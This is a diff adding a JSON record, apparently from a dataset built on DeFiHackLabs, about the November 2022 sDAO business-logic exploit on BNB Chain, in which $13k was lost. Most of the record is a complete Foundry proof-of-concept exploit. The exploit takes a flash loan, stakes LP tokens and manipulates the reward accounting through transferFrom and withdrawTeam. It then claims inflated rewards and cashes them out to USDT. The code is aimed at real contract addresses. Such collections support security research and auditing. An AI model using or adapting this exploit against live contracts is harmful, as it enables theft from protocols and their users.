@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221121_sdao",
+  "slug": "sdao_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "- sDAO",
+  "attack_date": "2022-11-21",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- sDAO - Business Logic Flaw - Lost: $13k - Lost: $13k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/8olidity/status/1594693686398316544\n// https://twitter.com/CertiKAlert/status/1594615286556393478\n// @TX\n// https://bscscan.com/tx/0xb3ac111d294ea9dedfd99349304a9606df0b572d05da8cedf47ba169d10791ed\n\ninterface sDAO is IERC20 {\n    function stakeLP(\n        uint256 _lpAmount\n    ) external;\n    function withdrawTeam(\n        address _token\n    ) external;\n    function getPerTokenReward() external view returns (uint256);\n    function userLPStakeAmount(\n        address account\n    ) external view returns (uint256);\n    function userRewardPerTokenPaid(\n        address account\n    ) external view returns (uint256);\n    function totalStakeReward() external view returns (uint256);\n    function lastTotalStakeReward() external view returns (uint256);\n    function pendingToken(\n        address account\n    ) external view returns (uint256);\n    function getReward() external;\n}\n\ncontract ContractTest is Test {\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    sDAO SDAO = sDAO(0x6666625Ab26131B490E7015333F97306F05Bf816);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x333896437125fF680f146f18c8A164Be831C4C71);\n    address dodo = 0x26d0c625e5F5D6de034495fbDe1F6e9377185618;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 23_241_440);\n    }\n\n    function testExploit() public {\n        USDT.approve(address(Router), type(uint256).max);\n        SDAO.approve(address(Router), type(uint256).max);\n        Pair.approve(address(Router), type(uint256).max);\n        Pair.approve(address(SDAO), type(uint256).max);\n        SDAO.approve(address(this), type(uint256).max);\n        DVM(dodo).flashLoan(0, 500 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        USDTToSDAO();\n        addUSDTsDAOLiquidity();\n        SDAO.stakeLP(Pair.balanceOf(address(this)) / 2);\n        // SDAO.transfer(address(Pair), SDAO.balanceOf(address(this)));\n        SDAO.transferFrom(address(this), address(Pair), SDAO.balanceOf(address(this))); // change totalStakeReward > lastTotalStakeReward\n        SDAO.withdrawTeam(address(Pair));\n        Pair.transfer(address(SDAO), 13 * 1e15);\n        // uint total = SDAO.totalStakeReward();\n        // uint lasttotal =SDAO.lastTotalStakeReward();\n        // uint stake = SDAO.userLPStakeAmount(address(this));\n        // uint paid = SDAO.userRewardPerTokenPaid(address(this));\n        // uint reward = SDAO.getPerTokenReward();\n        // uint pending = SDAO.pendingToken(address(this));\n        SDAO.getReward();\n        SDAOToUSDT();\n        USDT.transfer(dodo, 500 * 1e18);\n    }\n\n    function USDTToSDAO() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(USDT);\n        path[1] = address(SDAO);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            250 * 1e18, 0, path, address(this), block.timestamp + 60\n        );\n    }\n\n    function addUSDTsDAOLiquidity() internal {\n        Router.addLiquidity(\n            address(USDT),\n            address(SDAO),\n            USDT.balanceOf(address(this)),\n            SDAO.balanceOf(address(this)) / 2,\n            0,\n            0,\n            address(this),\n            block.timestamp + 60\n        );\n    }\n\n    function SDAOToUSDT() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(SDAO);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SDAO.balanceOf(address(this)), 0, path, address(this), block.timestamp + 60\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-11/SDAO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$13k"
+  }
+}
